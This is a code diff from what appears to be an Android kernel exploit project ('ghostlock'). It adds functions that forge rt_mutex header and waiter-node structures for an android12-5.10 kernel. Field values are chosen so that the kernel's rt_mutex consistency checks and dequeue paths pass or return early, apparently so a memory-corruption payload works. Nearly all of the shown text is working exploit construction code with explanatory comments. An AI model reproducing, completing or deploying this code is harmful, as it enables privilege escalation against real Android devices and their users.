@@ -116,6 +116,44 @@ namespace ghostlock::memory {
             task_offset, lock_offset, fake_task, fake_lock);
     }
 
+    bool build_rt_mutex_header(std::span<std::byte> header,
+                               const RtMutexHeaderSpec &spec) noexcept {
+        if (header.size() < kRtMutexHeaderBytes) return false;
+        /* +0x00 wait_lock = 0: qspinlock unlocked (android12-5.10
+         * __ARCH_SPIN_LOCK_UNLOCKED { .val = 0 }; _Q_LOCKED_VAL = 1). The
+         * 8-byte store also clears the pad to +0x08. */
+        if (!span_store64(header, 0x00, 0)) return false;
+        /* rb_root_cached: rb_root.rb_node and rb_leftmost = the single node
+         * (single-node tree => leftmost == root). */
+        if (!span_store64(header, 0x08, spec.waiter_node)) return false;
+        if (!span_store64(header, 0x10, spec.waiter_node)) return false;
+        /* owner: 0 takes rt_mutex_adjust_prio_chain's [9] clean exit right
+         * after the requeue (DIAGNOSIS10 §2). */
+        return span_store64(header, 0x18, spec.owner);
+    }
+
+    bool build_rt_mutex_waiter_node(std::span<std::byte> node,
+                                    const RtMutexWaiterSpec &spec) noexcept {
+        if (node.size() < kRtMutexWaiterNodeBytes) return false;
+        /* tree_entry: the verified single-node root encoding - rb_link_node
+         * on an empty tree stores parent raw (NULL => 0, RED), then
+         * __rb_insert's root case sets NULL|RB_BLACK: __rb_parent_color = 1
+         * (RB_RED=0, RB_BLACK=1). Children NULL. */
+        if (!span_store64(node, 0x00, 1)) return false;
+        if (!span_store64(node, 0x08, 0)) return false;
+        if (!span_store64(node, 0x10, 0)) return false;
+        /* pi_tree_entry: RB_CLEAR_NODE self-parent (== &pi_tree_entry), so
+         * rt_mutex_dequeue_pi's RB_EMPTY_NODE check early-returns. */
+        if (!span_store64(node, 0x18, spec.node_va + 0x18)) return false;
+        if (!span_store64(node, 0x20, 0)) return false;
+        if (!span_store64(node, 0x28, 0)) return false;
+        if (!span_store64(node, 0x30, spec.task)) return false;
+        /* lock: rt_mutex_top_waiter's BUG_ON(w->lock != lock) invariant. */
+        if (!span_store64(node, 0x38, spec.lock)) return false;
+        if (!span_store64(node, 0x40, spec.prio)) return false;
+        return span_store64(node, 0x48, 0);
+    }
+
     int32_t payload_builder_fixed_vector_test(void) {
         static const struct {
             uintptr_t target;
